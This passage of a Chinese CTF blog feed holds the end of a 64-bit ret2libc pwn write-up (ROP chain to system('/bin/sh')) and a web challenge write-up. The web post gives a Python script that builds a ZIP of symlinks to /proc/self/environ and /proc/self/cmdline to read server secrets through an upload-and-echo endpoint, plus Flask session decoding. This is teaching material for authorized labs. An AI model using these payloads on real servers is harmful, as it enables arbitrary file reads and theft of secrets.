+<td>链尾放 <code>p64(vul_func)</code></td>
+</tr>
+<tr>
+<td>9</td>
+<td>第二段发之前没收 <code>Input:\n</code></td>
+<td>只是多一行残留，不影响打</td>
+<td><code>recvuntil(b&quot;Input:\n&quot;)</code></td>
+</tr>
+<tr>
+<td>10</td>
+<td>选 32 位 libc</td>
+<td><code>system</code> 地址错，段错误</td>
+<td>看 ELF Class，选 <code>amd64</code></td>
+</tr>
+<tr>
+<td>11</td>
+<td>用 <code>p32</code> 拼 64 位地址</td>
+<td>地址被截断</td>
+<td>4 字节变量用 <code>p32</code>，地址用 <code>p64</code></td>
+</tr>
+<tr>
+<td>12</td>
+<td>远程忘记 <code>ssl=True</code></td>
+<td>连接被重置 &#x2F; 卡住</td>
+<td>按靶场要求加 <code>ssl=True, sni=HOST</code></td>
+</tr>
+</tbody></table>
+<h2 id="完整流程速查"><a href="#完整流程速查" class="headerlink" title="完整流程速查"></a>完整流程速查</h2><table>
+<thead>
+<tr>
+<th>步骤</th>
+<th>目的</th>
+<th>操作</th>
+<th>结果</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>1</td>
+<td>看结构</td>
+<td><code>file</code> &#x2F; <code>checksec</code> &#x2F; IDA</td>
+<td>64 位、No Canary、NX、No PIE</td>
+</tr>
+<tr>
+<td>2</td>
+<td>找溢出</td>
+<td>看 <code>vulnerable_function</code></td>
+<td><code>buf[128]</code>，<code>read 0x200</code></td>
+</tr>
+<tr>
+<td>3</td>
+<td>数偏移</td>
+<td>画栈图</td>
+<td><code>128 + 8 = 136</code></td>
+</tr>
+<tr>
+<td>4</td>
+<td>找 gadget</td>
+<td>ROPgadget</td>
+<td><code>pop rdi; ret</code>、<code>pop rsi; pop r15; ret</code>、<code>ret</code></td>
+</tr>
+<tr>
+<td>5</td>
+<td>发现缺口</td>
+<td><code>grep pop rdx</code></td>
+<td>没有 <code>pop rdx</code></td>
+</tr>
+<tr>
+<td>6</td>
+<td>借寄存器</td>
+<td>看 <code>read</code> 前的 <code>mov edx, 0x200</code></td>
+<td><code>rdx</code> 白给</td>
+</tr>
+<tr>
+<td>7</td>
+<td>第一段</td>
+<td><code>write(1, write_got, 0x200)</code></td>
+<td>泄露 write &#x2F; read &#x2F; <code>__libc_start_main</code></td>
+</tr>
+<tr>
+<td>8</td>
+<td>查 libc</td>
+<td><code>LibcSearcher</code> + 两个 <code>add_condition</code></td>
+<td>选中 2.23 amd64</td>
+</tr>
+<tr>
+<td>9</td>
+<td>算地址</td>
+<td><code>libc_base + dump(...)</code></td>
+<td><code>system</code>、<code>/bin/sh</code></td>
+</tr>
+<tr>
+<td>10</td>
+<td>第二段</td>
+<td><code>ret; pop rdi; /bin/sh; system</code></td>
+<td>shell</td>
+</tr>
+<tr>
+<td>11</td>
+<td>拿 flag</td>
+<td><code>cat /flag</code></td>
+<td>flag 到手</td>
+</tr>
+</tbody></table>
+<h2 id="小结"><a href="#小结" class="headerlink" title="小结"></a>小结</h2><p>这道题把 ret2libc 里几个容易混的点串在了一起：</p>
+<ul>
+<li><strong>没有 <code>system</code> 不代表不能打</strong>：动态链接的程序，<code>system</code> 在 libc 里，泄露一个已知函数就能算出整个 libc；</li>
+<li><strong>参数寄存器凑不齐，先别急着找 gadget</strong>：<code>read</code> 之前留下的 <code>rdx = 0x200</code> 就是白给的第三个参数，这是本题的核心；</li>
+<li><strong>“借寄存器”依赖实现细节</strong>：<code>rdx</code> 是 caller-saved，能活下来是因为 glibc <code>read</code> 和 PLT 解析器恰好不动它，换环境要重新确认；</li>
+<li><strong>GOT 必须先解析</strong>：没调用过的函数，GOT 里还是 PLT 桩，泄露出来是 <code>0x400...</code>；</li>
+<li><strong>一次 dump 多个符号</strong>：<code>write</code> 排在 <code>.got.plt</code> 第一位，<code>0x200</code> 字节刚好把三个符号一起带出来；</li>
+<li><strong><code>recvn</code> 而不是 <code>recv</code></strong>：TCP 会短读，按固定偏移切片时必须读满；</li>
+<li><strong>栈对齐是在调奇偶</strong>：链首的 <code>ret</code> 是为了让第二段的 <code>system</code> 在 <code>rsp % 16 == 8</code> 时进入。</li>
+</ul>
+<p>最后留三个问题，你可以自己想一想：</p>
+<ol>
+<li>如果这题连 <code>read</code> 都没有（只有一个 <code>gets</code>，没有现成的 <code>mov edx, ...</code>），你还能从哪里“借”到一个可控的 <code>rdx</code>？</li>
+<li>如果 <code>write</code> 不是 <code>.got.plt</code> 的第一个槽位，而是排在 <code>read</code> 后面，<code>elf.got[&#39;write&#39;] - write_got</code> 这个偏移还成立吗？如果不成立，接收和切片要怎么改？</li>
+<li>如果第一段泄露完之后不回 <code>vulnerable_function</code>，而是回 <code>main</code>，栈对齐会怎么变？第二段还需要链首的 <code>ret</code> 吗？</li>
+</ol>
+<p>下一步可以练：带 Canary 的 ret2libc（先泄露 Canary 再溢出）、给了 libc 文件的版本（不用 LibcSearcher，直接 <code>ELF()</code> 读偏移），以及把第一段改成 <code>puts</code> 泄露单个地址、体会一下 <code>\x00</code> 截断和 <code>recvn(6)</code> 的区别。</p>
+]]></content>
+      <categories>
+        <category>CTF</category>
+        <category>Pwn</category>
+        <category>栈溢出</category>
+      </categories>
+      <tags>
+        <tag>Pwn</tag>
+        <tag>栈溢出</tag>
+        <tag>pwntools</tag>
+        <tag>ROP</tag>
+        <tag>ret2libc</tag>
+        <tag>泄露 libc</tag>
+        <tag>LibcSearcher</tag>
+        <tag>GOT</tag>
+        <tag>PLT</tag>
+        <tag>64位</tag>
+        <tag>栈对齐</tag>
+        <tag>Jarvis OJ</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>国赛总决赛复现 babypython：ZIP 符号链接读 /proc/self/environ，绕过 admin 拿 flag</title>
+    <url>//2026/12/02/web-ctf-babypython/</url>
+    <content><![CDATA[<div class="note primary flat"><p><strong>一分钟速览</strong></p>
+<ul>
+<li><strong>难度</strong>：入门（会一点 Python 和 Linux 文件系统会更顺）</li>
+<li><strong>考点</strong>：ZIP 符号链接、<code>external_attr</code>、<code>/proc/self/environ</code>、uWSGI 进程模型、任意文件读取、二进制回显处理</li>
+<li><strong>入口</strong>：<code>/upload</code>，只收 Zip，解压后把文件内容回显出来</li>
+<li><strong>指纹</strong>：响应头 <code>Server: openresty</code>，Cookie 是 Flask 的 <code>session</code></li>
+<li><strong>关键构造</strong>：<code>zi.create_system = 3</code> + <code>zi.external_attr = (stat.S_IFLNK | 0o777) &lt;&lt; 16</code></li>
+<li><strong>读取目标</strong>：<code>/sys/class/net/eth0/address</code>（验证）、<code>/proc/self/cmdline</code>（找程序）、<code>/proc/self/environ</code>（找 FLAG）</li>
+<li><strong>关键前提</strong>：解压器必须会把 ZIP 里的条目还原成符号链接，<code>unzip</code> 可以，Python 的 <code>zipfile</code> 不行</li>
+<li><strong>结果</strong>：<code>FLAG=CTF2{0e56a421-ea35-41d1-838c-a0e431a41bdb}</code></li>
+<li><strong>思考题</strong>：文中有 13 道，答案默认折叠，建议先自己想一遍</li>
+</ul>
+</div>
+
+<div class="note info flat"><p><strong>阅读说明</strong></p>
+<ul>
+<li><strong>前置知识</strong>：HTTP 请求与响应、Linux 文件系统（符号链接、<code>/proc</code>）、Python 基础、Flask 的 session 大概是什么</li>
+<li><strong>工具</strong>：浏览器开发者工具、<code>flask-unsign</code>、Python 的 <code>zipfile</code> &#x2F; <code>stat</code>、<code>unzip</code>、<code>curl</code>、<code>strings</code>、<code>grep</code></li>
+<li><strong>环境</strong>：Linux（Kali &#x2F; Ubuntu）。文中的靶场地址是当时的临时环境，现在多半已经失效，请换成自己的靶场或本地环境</li>
+<li><strong>知识点索引</strong>：每个章节标题下面的 <code>01 文件上传基础 Lv.2</code> 小标签，对应页面上方“做题指引”星图里的浮动小球。点小球会跳到对应章节并高亮</li>
+<li>本文所有操作仅用于<strong>授权靶场和本地环境</strong>，请勿对未授权的目标做任何测试</li>
+</ul>
+</div>
+
+<div class="note default flat"><p><strong>做题路线</strong></p>
+<p><code>看页面</code> → <code>传普通文件被拒</code> → <code>传 Zip 看回显</code> → <code>看响应头和 Cookie 认技术栈</code> → <code>flask-unsign 解码 session</code> → <code>想清楚“解压 + 回显”能干什么</code> → <code>构造带符号链接的 Zip</code> → <code>unzip 还原软链</code> → <code>读 /proc/self/environ</code> → <code>strings | grep -a</code> → flag</p>
+</div>
+
+<h2 id="先看题：一个只收-Zip-的上传口"><a href="#先看题：一个只收-Zip-的上传口" class="headerlink" title="先看题：一个只收 Zip 的上传口"></a>先看题：一个只收 Zip 的上传口</h2><p class="kp-index"><span class="kp-index__no">01</span><span class="kp-index__name">文件上传基础</span><span class="kp-index__lv">Lv.2</span></p>
+
+<p>打开页面，只有一句话和一个上传框：</p>
+<p><img src="/2026/12/02/web-ctf-babypython/01-upload-page.png" alt="上传页面"></p>
+<p><em>图 1：<code>Hello, guest.</code>，想听秘密得先成为 admin，下面是一个文件选择框和 Submit</em></p>
+<p>先按最普通的思路试：传一个文本文件。服务端不收，只认 Zip。换成 Zip 之后，页面直接把解压出来的内容回显了：</p>
+<p><img src="/2026/12/02/web-ctf-babypython/02-zip-echo.png" alt="Zip 回显"></p>
+<p><em>图 2：Zip 里放了一个内容为 <code>ffffffffff</code> 的文件，响应体就是 <code>ffffffffff</code></em></p>
+<p>看一下响应头：</p>
+<p><img src="/2026/12/02/web-ctf-babypython/03-response-headers.png" alt="响应头"></p>
+<p><em>图 3：<code>HTTP/2 200</code>、<code>Server: openresty</code>、<code>Content-Type: text/html; charset=utf-8</code>、<code>Content-Length: 11</code></em></p>
+<p>到这一步，已经能拼出服务端的大致行为：</p>
+<table>
+<thead>
+<tr>
+<th>输入</th>
+<th>服务端行为</th>
+<th>现象</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>普通文件</td>
+<td>拒绝</td>
+<td>提示只收 Zip</td>
+</tr>
+<tr>
+<td>Zip</td>
+<td>解压，逐个读取文件内容</td>
+<td>把内容拼起来返回</td>
+</tr>
+<tr>
+<td>Zip 里的普通文件</td>
+<td>当普通文件读</td>
+<td>原样回显</td>
+</tr>
+</tbody></table>
+<p>“<strong>解压 + 读取 + 回显</strong>”这三个动作凑在一起，就是一个很危险的组合：解压让攻击者决定磁盘上出现什么文件，读取又让攻击者拿到文件内容。如果服务端在读取时<strong>跟随符号链接</strong>，我们就可以让“读文件”变成“读任意文件”。</p>
+<p>后面要做的，就是验证这一点。</p>
+<details class="note nx-note think">
+<summary><p><strong>思考 01｜为什么“只收 Zip + 解压回显”是危险组合？</strong></p>
+</summary>
+<div class="nx-note__body"><p>单独看，每个功能都不算漏洞：</p>
+<ul>
+<li>只收 Zip：限制上传类型；</li>
+<li>解压：方便用户批量上传；</li>
+<li>回显：告诉用户解压结果。</li>
+</ul>
+<p>但解压会把 <strong>ZIP 里记录的文件系统元数据</strong>原样还原到服务器上，其中就包括文件类型。攻击者可以在 Zip 里放一个“符号链接”条目，解压器一还原，磁盘上就多了一个指向任意路径的链接。应用再按文件名去读，<code>open()</code> 会跟随这个链接，读到的就是链接目标。</p>
+<p>一句话：<strong>上传的是压缩包，落地的是文件系统对象。</strong> 只要解压器信任包里的类型信息，攻击者就能借它造出自己造不出来的文件。</p>
+</div>
+</details>
+
+<h2 id="从响应头认出技术栈"><a href="#从响应头认出技术栈" class="headerlink" title="从响应头认出技术栈"></a>从响应头认出技术栈</h2><p class="kp-index"><span class="kp-index__no">02</span><span class="kp-index__name">技术栈识别</span><span class="kp-index__lv">Lv.2</span></p>
+
+<p>响应里有两个很有用的信号。</p>
+<p>第一个是 <code>Server: openresty</code>。openresty 本质上是 <strong>nginx + Lua</strong>，通常放在最前面做反向代理、静态资源、限流之类的工作。它只能说明“前面站着一个 nginx”，不能直接说明后端语言。</p>
+<p>第二个是 Cookie：</p>
+<p><img src="/2026/12/02/web-ctf-babypython/04-session-cookie.png" alt="Flask session"></p>
+<p><em>图 4：<code>Cookie: session=eyJ1c2VybmFtZSI6Imd1ZXN0In0...</code>，这是 Flask 的签名 session</em></p>
+<p>Flask 的 session cookie 长这样：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">base64url(JSON 数据).时间戳.HMAC 签名</span><br></pre></td></tr></table></figure>
+
+<p><code>eyJ1c2VybmFtZSI6Imd1ZXN0In0</code> 这一段 base64 解码后就是 <code>&#123;&quot;username&quot;:&quot;guest&quot;&#125;</code>。看到这种格式，基本可以确定后端是 <strong>Flask</strong>。</p>
+<p>再结合常见的 Python 部署方式，架构大概率是：</p>
+<p><img src="/2026/12/02/web-ctf-babypython/06-architecture.png" alt="架构"></p>
+<p><em>图 5：用户浏览器 → Nginx &#x2F; openresty 反向代理 → uWSGI 应用服务器 → Flask 应用</em></p>
+<p>这个推断在后面的 <code>/proc/self/cmdline</code> 里会被证实：进程命令行里能看到 <code>uwsgi</code>。现在先记住这个结构，第 7 节会解释它为什么和 flag 有关。</p>
+<details class="note nx-note think">
+<summary><p><strong>思考 02｜只看 <code>Server: openresty</code> 能确定后端是 Python 吗？</strong></p>
+</summary>
+<div class="nx-note__body"><p>不能。</p>
+<p><code>Server</code> 头描述的是<strong>直接返回响应的那一层</strong>。这里最前面是 openresty，它完全可以把请求转发给 PHP、Java、Go、Python 的任何后端，响应头里仍然只写 <code>openresty</code>。</p>
+<p>真正有用的信号是 Cookie 的格式：<code>session=base64.timestamp.hmac</code> 是 Flask &#x2F; itsdangerous 的典型格式。再结合报错页、静态资源路径、<code>/proc/self/cmdline</code>，才能把技术栈钉死。</p>
+<p>指纹识别永远是<strong>多条证据交叉</strong>，不要只凭一个头下结论。</p>
+</div>
+</details>
+
+<h2 id="Flask-Session-里写着-username-guest"><a href="#Flask-Session-里写着-username-guest" class="headerlink" title="Flask Session 里写着 username&#x3D;guest"></a>Flask Session 里写着 username&#x3D;guest</h2><p class="kp-index"><span class="kp-index__no">03</span><span class="kp-index__name">Cookie 信任</span><span class="kp-index__lv">Lv.3</span></p>
+
+<p>把 Cookie 里的 session 解出来：</p>
+<p><img src="/2026/12/02/web-ctf-babypython/05-flask-unsign.png" alt="flask-unsign 解码"></p>
+<p><em>图 6：<code>flask-unsign --decode --cookie &#39;...&#39;</code> 输出 <code>&#123;&#39;username&#39;: &#39;guest&#39;&#125;</code></em></p>
+<p>命令是：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">flask-unsign --decode --cookie <span class="string">&#x27;eyJ1c2VybmFtZSI6Imd1ZXN0In0.HfFkaA.Nvg66wcP7CNoZ2cdTAec1gJVvQ&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<p>结果：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">&#123;&#x27;username&#x27;: &#x27;guest&#x27;&#125;</span><br></pre></td></tr></table></figure>
+
+<p>页面上那句 “you should become admin first”，对应的判断大概就是：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> session.get(<span class="string">&#x27;username&#x27;</span>) == <span class="string">&#x27;admin&#x27;</span>:</span><br><span class="line">    <span class="keyword">return</span> secret</span><br></pre></td></tr></table></figure>
+
+<p>现在有两条路：</p>
+<table>
+<thead>
+<tr>
+<th>路线</th>
+<th>需要什么</th>
+<th>难点</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>伪造 admin</td>
+<td>Flask 的 <code>SECRET_KEY</code></td>
+<td>key 要够弱、能爆破；否则签不出来</td>
+</tr>
+<tr>
+<td>绕过 admin</td>
+<td>任意文件读取</td>
+<td>不需要碰 session，直接读服务器上的文件</td>
+</tr>
+</tbody></table>
+<p><code>flask-unsign --decode</code> 只是<strong>解码</strong>，不是伪造。它把 base64 的 payload 拆出来给你看，不需要 secret key；但要重新签一个 <code>username=admin</code> 的 cookie，就必须知道 <code>SECRET_KEY</code>。</p>
+<p>这题我们走第二条：不跟 admin 检查纠缠，直接用 Zip 符号链接读文件。</p>
+<details class="note nx-note think">
+<summary><p><strong>思考 03｜为什么 <code>flask-unsign --decode</code> 不需要 secret key？</strong></p>
+</summary>
+<div class="nx-note__body"><p>因为 Flask session 的 payload <strong>不是加密的，只是签名</strong>。</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">base64url(&#123;&quot;username&quot;:&quot;guest&quot;&#125;).时间戳.HMAC</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li>第一部分是明文 JSON 的 base64url，谁都能解开；</li>
+<li>第三部分是签名，用来防篡改；</li>
+<li><code>--decode</code> 只做第一步，当然不需要 key。</li>
+</ul>
+<p><code>--unsign</code> &#x2F; <code>--sign</code> 才需要 key：前者拿字典去爆破，后者用已知 key 重新签名。<strong>能读 ≠ 能改。</strong></p>
+</div>
+</details>
+
+<details class="note nx-note think">
+<summary><p><strong>思考 04｜如果只走“伪造 admin”这条路，可能卡在哪？</strong></p>
+</summary>
+<div class="nx-note__body"><p>三个地方：</p>
+<ol>
+<li><strong>secret key 不够弱</strong>：<code>flask-unsign --unsign --wordlist</code> 本质是字典爆破，key 是随机长串就爆不出来；</li>
+<li><strong>payload 结构不对</strong>：Flask 的 session 由 <code>itsdangerous</code> 签名，序列化格式、时间戳、盐都要对，手搓容易失败；</li>
+<li><strong>没有源码</strong>：不知道 admin 判断到底读哪个字段，是 <code>username</code>、<code>role</code> 还是别的。</li>
+</ol>
+<p>这题有任意文件读取，读一下 <code>/proc/self/environ</code> 或应用源码，往往能直接看到 <code>SECRET_KEY</code> 和判断逻辑。<strong>先拿信息，再决定要不要伪造</strong>，比一上来硬爆 key 稳得多。</p>
+</div>
+</details>
+
+<h2 id="ZIP-符号链接：让解压替我们造一个文件指针"><a href="#ZIP-符号链接：让解压替我们造一个文件指针" class="headerlink" title="ZIP 符号链接：让解压替我们造一个文件指针"></a>ZIP 符号链接：让解压替我们造一个文件指针</h2><p class="kp-index"><span class="kp-index__no">04</span><span class="kp-index__name">ZIP 符号链接</span><span class="kp-index__lv">Lv.4</span></p>
+
+<p>先复习一下符号链接。Linux 下：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="built_in">echo</span> <span class="string">&quot;secret data&quot;</span> &gt; secret.txt</span><br><span class="line"><span class="built_in">ln</span> -s secret.txt link.txt</span><br><span class="line"><span class="built_in">ls</span> -l</span><br></pre></td></tr></table></figure>
+
+<p>目录结构变成：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">.</span><br><span class="line">├── secret.txt</span><br><span class="line">└── link.txt -&gt; secret.txt</span><br></pre></td></tr></table></figure>
+
+<p><code>link.txt</code> 不是副本，它只是一个“指针”，内容是目标路径。读它的时候，内核会顺着指针找到 <code>secret.txt</code>：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="built_in">cat</span> link.txt        <span class="comment"># 输出 secret data</span></span><br><span class="line"><span class="built_in">readlink</span> link.txt   <span class="comment"># 输出 secret.txt</span></span><br></pre></td></tr></table></figure>
+
+<p>ZIP 格式完全可以记录这种文件。一个 ZIP 条目除了文件名和数据，还带<strong>外部属性</strong>（<code>external_attr</code>），Unix 下高 16 位就是文件模式。把模式标成 <code>S_IFLNK</code>，数据写成目标路径，这个条目在语义上就是一个符号链接：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">rd.zip</span><br><span class="line">├── mac      -&gt; /sys/class/net/eth0/address</span><br><span class="line">├── cmdline  -&gt; /proc/self/cmdline</span><br><span class="line">└── environ  -&gt; /proc/self/environ</span><br></pre></td></tr></table></figure>
+
+<p>如果服务端用 <code>unzip</code> 这类<strong>会还原 Unix 文件属性</strong>的工具解压，磁盘上就会出现真正的符号链接：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">/tmp/upload/xxxx/</span><br><span class="line">├── mac      -&gt; /sys/class/net/eth0/address</span><br><span class="line">├── cmdline  -&gt; /proc/self/cmdline</span><br><span class="line">└── environ  -&gt; /proc/self/environ</span><br></pre></td></tr></table></figure>
+
+<p>应用接下来按文件名读取并回显，<code>open(&quot;.../environ&quot;)</code> 会跟随链接，读到的就是 <code>/proc/self/environ</code>。<strong>我们传的是压缩包，服务端替我们建了一个指向任意文件的指针。</strong></p>
+<p>这和 <strong>Zip Slip</strong> 不是一回事：</p>
+<table>
+<thead>
+<tr>
+<th>漏洞</th>
+<th>利用方式</th>
+<th>结果</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Zip Slip</td>
+<td>条目名写成 <code>../../etc/cron.d/x</code></td>
+<td>路径穿越，写到解压目录之外</td>
+</tr>
+<tr>
+<td>Zip 符号链接</td>
+<td>条目类型标成 <code>S_IFLNK</code>，内容是目标路径</td>
+<td>解压出软链，读取时跟随到任意文件</td>
+</tr>
+</tbody></table>
+<p>这里有一个<strong>非常关键的复现细节</strong>：Python 自带的 <code>zipfile.extractall()</code> <strong>不会</strong>还原符号链接。它会把 <code>S_IFLNK</code> 条目当成普通文件，把“目标路径”写成文件内容：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">python zipfile: environ islink=False content=b&#x27;/proc/self/environ&#x27;</span><br><span class="line">unzip:          environ islink=yes  target=/proc/self/environ</span><br></pre></td></tr></table></figure>
+
+<p>所以：</p>
+<ul>
+<li>靶场能打通，说明服务端用的是 <code>unzip</code>、<code>bsdtar</code>、<code>7z</code> 或 libarchive 这类会还原软链的解压方式；</li>
+<li>如果你本地用 Python <code>zipfile</code> 复现，看到的只会是一行路径字符串，不是文件内容；</li>
+<li>想本地验证，老老实实用 <code>unzip rd.zip -d out</code>，再 <code>ls -l out</code>。</li>
+</ul>
+<details class="note nx-note think">
+<summary><p><strong>思考 05｜为什么 Python 的 <code>zipfile</code> 不还原符号链接？</strong></p>
+</summary>
+<div class="nx-note__body"><p>因为 <code>zipfile</code> 的定位是“读写 ZIP 里的数据”，不是“还原一个完整的 Unix 文件系统”。它的 <code>_extract_member()</code> 对每个条目都是：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">with</span> <span class="built_in">open</span>(targetpath, <span class="string">&quot;wb&quot;</span>) <span class="keyword">as</span> target:</span><br><span class="line">    shutil.copyfileobj(source, target)</span><br></pre></td></tr></table></figure>
+
+<p>不管条目记录的是什么文件类型，统一当普通文件写。<code>external_attr</code> 里的 <code>S_IFLNK</code> 位被忽略了。</p>
+<p>这既是兼容性选择，也是安全选择：如果默认还原软链，<code>extractall()</code> 很容易被做成任意文件读写。需要软链语义时，得自己解析 <code>external_attr</code> 并调用 <code>os.symlink()</code>。</p>
+</div>
+</details>
+
+<details class="note nx-note think">
+<summary><p><strong>思考 06｜如果服务端偏偏用的就是 Python <code>zipfile</code>，这个 payload 会怎样？</strong></p>
+</summary>
+<div class="nx-note__body"><p>它会在解压目录里生成一个<strong>普通文件</strong>，文件内容就是字符串 <code>/proc/self/environ</code>。应用读取并回显时，你看到的是这行路径，不是环境变量。</p>
+<p>这时候符号链接这一招就失效了，得换思路：</p>
+<ul>
+<li>看有没有 Zip Slip（条目名 <code>../</code>）能覆盖模板、配置或静态文件；</li>
+<li>看解压后有没有“按文件名拼接路径”的地方，能不能配合路径穿越；</li>
+<li>找别的任意文件读取点，比如下载接口、日志接口、模板加载。</li>
+</ul>
+<p>所以打之前先判断解压器，别把 <code>unzip</code> 的行为默认套到所有服务端上。</p>
+</div>
+</details>
+
+<h2 id="用-Python-造一个带符号链接的-Zip"><a href="#用-Python-造一个带符号链接的-Zip" class="headerlink" title="用 Python 造一个带符号链接的 Zip"></a>用 Python 造一个带符号链接的 Zip</h2><p class="kp-index"><span class="kp-index__no">05</span><span class="kp-index__name">ZIP 外部属性</span><span class="kp-index__lv">Lv.4</span></p>
+
+<p>用 Python 的 <code>zipfile</code> 手工写条目：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> zipfile, stat</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">add_symlink</span>(<span class="params">zf, linkname, target</span>):</span><br><span class="line">    zi = zipfile.ZipInfo(linkname)</span><br><span class="line">    zi.create_system = <span class="number">3</span>                                  <span class="comment"># Unix</span></span><br><span class="line">    zi.external_attr = (stat.S_IFLNK | <span class="number">0o777</span>) &lt;&lt; <span class="number">16</span>       <span class="comment"># 文件类型 + 权限，放到高 16 位</span></span><br><span class="line">    zi.compress_type = zipfile.ZIP_STORED                 <span class="comment"># 软链目标很短，不压缩</span></span><br><span class="line">    zf.writestr(zi, target.encode())                      <span class="comment"># 数据就是目标路径</span></span><br><span class="line"></span><br><span class="line">links = &#123;</span><br><span class="line">    <span class="string">&quot;mac&quot;</span>:     <span class="string">&quot;/sys/class/net/eth0/address&quot;</span>,</span><br><span class="line">    <span class="string">&quot;cmdline&quot;</span>: <span class="string">&quot;/proc/self/cmdline&quot;</span>,</span><br><span class="line">    <span class="string">&quot;environ&quot;</span>: <span class="string">&quot;/proc/self/environ&quot;</span>,</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="keyword">with</span> zipfile.ZipFile(<span class="string">&quot;rd.zip&quot;</span>, <span class="string">&quot;w&quot;</span>) <span class="keyword">as</span> z:</span><br><span class="line">    <span class="keyword">for</span> name, target <span class="keyword">in</span> links.items():</span><br><span class="line">        add_symlink(z, name, target)</span><br></pre></td></tr></table></figure>
+
+<p>逐行拆开看。</p>
+<h3 id="create-system-3"><a href="#create-system-3" class="headerlink" title="create_system = 3"></a><code>create_system = 3</code></h3><p>ZIP 的每个条目都有一个 “version made by” 字段，高字节表示创建它的操作系统：</p>
+<table>
+<thead>
+<tr>
+<th>值</th>
+<th>系统</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>0</code></td>
+<td>MS-DOS &#x2F; FAT</td>
+</tr>
+<tr>
+<td><code>3</code></td>
+<td>Unix</td>
+</tr>
+</tbody></table>
+<p><code>external_attr</code> 怎么解释，取决于这个字段。设成 <code>3</code>，解压器才会把高 16 位当成 Unix 文件模式；设成 <code>0</code>，它可能按 DOS 属性解释，符号链接就没了。</p>
+<h3 id="external-attr-stat-S-IFLNK-0o777-16"><a href="#external-attr-stat-S-IFLNK-0o777-16" class="headerlink" title="external_attr = (stat.S_IFLNK | 0o777) &lt;&lt; 16"></a><code>external_attr = (stat.S_IFLNK | 0o777) &lt;&lt; 16</code></h3><p><code>external_attr</code> 是 32 位字段。Unix 下，文件模式放在<strong>高 16 位</strong>，低 16 位留给 DOS 属性。所以要先组合模式，再左移 16 位。</p>
+<p><code>stat.S_IFLNK</code> 是文件类型位，表示“符号链接”；<code>0o777</code> 是权限位：</p>
+<table>
+<thead>
+<tr>
+<th>位</th>
+<th>含义</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Owner <code>7</code></td>
+<td>读、写、执行</td>
+</tr>
+<tr>
+<td>Group <code>7</code></td>
+<td>读、写、执行</td>
+</tr>
+<tr>
+<td>Others <code>7</code></td>
+<td>读、写、执行</td>
+</tr>
+</tbody></table>
+<p>按位或得到 <code>0o120777</code>：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">0o120000   S_IFLNK（符号链接）</span><br><span class="line">| 0o777    权限</span><br><span class="line">= 0o120777</span><br><span class="line">&lt;&lt; 16     放到 external_attr 的高 16 位</span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<p>小细节：Linux 上符号链接的权限位其实被忽略，永远是 <code>lrwxrwxrwx</code>。这里写 <code>0o777</code> 是惯例，真正决定“它是软链”的是 <code>S_IFLNK</code> 这个类型位。</p>
+</blockquote>
+<h3 id="compress-type-ZIP-STORED"><a href="#compress-type-ZIP-STORED" class="headerlink" title="compress_type = ZIP_STORED"></a><code>compress_type = ZIP_STORED</code></h3><p>符号链接的数据就是目标路径，通常只有几十字节，没必要压缩。用 <code>ZIP_STORED</code> 最接近 <code>unzip</code> 的预期：解压时直接拿这段数据去 <code>symlink()</code>。</p>
+<h3 id="zf-writestr-zi-target-encode"><a href="#zf-writestr-zi-target-encode" class="headerlink" title="zf.writestr(zi, target.encode())"></a><code>zf.writestr(zi, target.encode())</code></h3><p>普通文件这里写的是文件内容；符号链接这里写的是<strong>目标路径</strong>。别写成 <code>secret.txt</code> 的内容，写 <code>secret.txt</code> 这个路径本身。</p>
+<details class="note nx-note think">
+<summary><p><strong>思考 07｜为什么权限写 <code>0o777</code>，而不是 <code>0o644</code>？</strong></p>
+</summary>
+<div class="nx-note__body"><p>因为对符号链接来说，权限位基本没有意义。</p>
+<p>Linux 创建软链时，权限固定是 <code>0777</code>，<code>chmod</code> 也改不了它（<code>chmod</code> 会作用到目标文件上）。解压器判断“这是不是软链”看的是 <code>S_IFLNK</code> 类型位，不是 <code>rwx</code>。</p>
+<p>写 <code>0o644</code> 大概率也能被识别成软链，但 <code>0o777</code> 是社区里最常见的写法，和 <code>ln -s</code> 创建出来的结果一致，少一个变量。</p>
+</div>
+</details>
+
+<details class="note nx-note think">
+<summary><p><strong>思考 08｜如果 <code>create_system</code> 保持默认的 <code>0</code>，会怎样？</strong></p>
+</summary>
+<div class="nx-note__body"><p><code>external_attr</code> 会被当成 DOS 属性来解释，高 16 位里的 <code>0o120777</code> 不会被识别成 Unix 文件模式。解压器会把它当普通文件，把目标路径写成文件内容。</p>
+<p><code>create_system</code> 和 <code>external_attr</code> 是一对：<strong>一个声明“用 Unix 语义解释”，一个提供 Unix 模式位。</strong> 只改其中一个，符号链接都建不出来。</p>
+</div>
+</details>
+
+<h2 id="读什么：-proc-和-sys-的信息金矿"><a href="#读什么：-proc-和-sys-的信息金矿" class="headerlink" title="读什么：&#x2F;proc 和 &#x2F;sys 的信息金矿"></a>读什么：&#x2F;proc 和 &#x2F;sys 的信息金矿</h2><p class="kp-index"><span class="kp-index__no">06</span><span class="kp-index__name">/proc 信息读取</span><span class="kp-index__lv">Lv.3</span></p>
+
